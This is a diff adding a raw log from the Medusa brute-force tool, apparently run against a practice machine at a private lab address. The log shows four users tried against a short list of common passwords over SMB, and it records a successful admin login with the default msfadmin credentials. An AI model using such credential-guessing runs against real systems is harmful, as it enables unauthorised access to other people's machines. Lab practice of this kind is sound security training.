@@ -1,0 +1,35 @@
+
+GENERAL: Parallel Hosts: 1 Parallel Logins: 1
+GENERAL: Total Hosts: 1 
+GENERAL: Total Users: 4
+GENERAL: Total Passwords: 4
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-12-18 17:57:16 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (1 of 4, 0 complete) Password: 123456 (1 of 4 complete)
+2026-12-18 17:57:16 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (1 of 4, 0 complete) Password: mpassword (2 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (1 of 4, 0 complete) Password: qwerty (3 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: user (1 of 4, 0 complete) Password: msfadmin (4 of 4 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 4, 1 complete) Password: 123456 (1 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 4, 1 complete) Password: mpassword (2 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 4, 1 complete) Password: qwerty (3 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (2 of 4, 1 complete) Password: msfadmin (4 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: admin (3 of 4, 2 complete) Password: 123456 (1 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: admin (3 of 4, 2 complete) Password: mpassword (2 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: admin (3 of 4, 2 complete) Password: qwerty (3 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: admin (3 of 4, 2 complete) Password: msfadmin (4 of 4 complete)
+GENERAL: smbnt.mod: Server requested ENCRYPTED password without security signatures.
+GENERAL: smbnt.mod: Server machine name: 
+GENERAL: smbnt.mod: Server primary domain: WORKGROUP
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (4 of 4, 3 complete) Password: 123456 (1 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (4 of 4, 3 complete) Password: mpassword (2 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (4 of 4, 3 complete) Password: qwerty (3 of 4 complete)
+2026-12-18 17:57:17 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: root (4 of 4, 3 complete) Password: msfadmin (4 of 4 complete)
+GENERAL: Medusa has finished.
